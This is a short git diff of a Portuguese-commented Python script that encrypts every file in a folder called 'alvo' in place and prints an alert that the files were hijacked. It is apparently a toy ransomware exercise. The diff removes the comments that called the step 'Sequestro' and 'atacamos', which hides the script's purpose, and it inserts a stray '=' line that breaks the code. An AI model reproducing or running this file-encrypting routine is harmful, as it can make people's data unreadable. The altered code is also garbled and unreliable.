@@ -24,7 +24,7 @@ def encriptar_pasta(nome_pasta):
             with open(caminho, "rb") as file:
                 dados = file.read() # Lê os bytes originais
             
-            # O "Sequestro": transforma dados em algo ilegível
+            # transforma dados em algo ilegível
             dados_criptografados = f.encrypt(dados)
             
             with open(caminho, "wb") as file:
@@ -34,9 +34,9 @@ def encriptar_pasta(nome_pasta):
 
 
 if __name__ == "__main__":
-    # Primeiro geramos a chave (comente essa linha após a primeira execução se quiser manter a mesma chave)
+=
     gerar_chave()
     
-    # Agora atacamos a pasta alvo
+    
     encriptar_pasta("alvo")
     print("\n[!] ALERTA: Todos os arquivos em 'alvo' foram criptografados!")
